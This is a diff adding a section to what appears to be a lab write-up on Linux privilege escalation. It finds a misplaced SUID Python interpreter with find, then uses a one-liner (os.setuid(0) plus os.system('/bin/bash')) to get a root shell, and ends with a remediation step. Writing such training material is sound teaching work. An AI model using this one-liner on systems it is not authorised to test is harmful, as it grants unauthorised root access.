@@ -298,6 +298,37 @@ rm /etc/update-motd.d/99-lab-pwn
 
 **Weakness exploited:** SUID makes a program run with its owner's privileges. A general-purpose interpreter can open files and run commands, so a SUID Python is effectively a root shell. Legitimate SUID tools like `sudo` are written to drop privileges; interpreters are not.
 
+## Discovery 
+### List every SUID file on the system and look for the one that does not belong
+```
+find / -perm -4000 -type f 2>/dev/null
+# Expected Output:
+/usr/bin/sudo
+/usr/bin/su
+/usr/bin/mount
+/opt/lab/bin/python3
+
+ls -la /opt/lab/bin/python3
+```
+* Expected stock results: `/usr/bin/sudo`, `/usr/bin/su`, `/usr/bin/mount`
+* The anomaly: `/opt/lab/bin/python3`. An interpreter is not on the legitimate SUID list, and it does not live in a standard path.
+
+## Exploitation
+```
+/opt/lab/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+id
+```
+* `-c` runs the following text as a Python program.
+* Single quotes stop your shell from interpreting the Python code.
+* `os.setuid(0)` promotes the real UID to 0; this is allowed because the effective UID is already 0 via SUID.
+* `os.system("/bin/bash")` starts a shell inside that now-root process.
+
+## Proof
+One-liner, the id output (uid=0), and your hostname.
+[SCREENSHOT]
+
+## Remediation
+Never set SUID on scripting interpreters; remove it with `chmod u-s /opt/lab/bin/python3`. Treat any SUID binary outside `/usr/bin`, `/usr/sbin`, `/bin`, `/sbin` with suspicion.
 
 
 
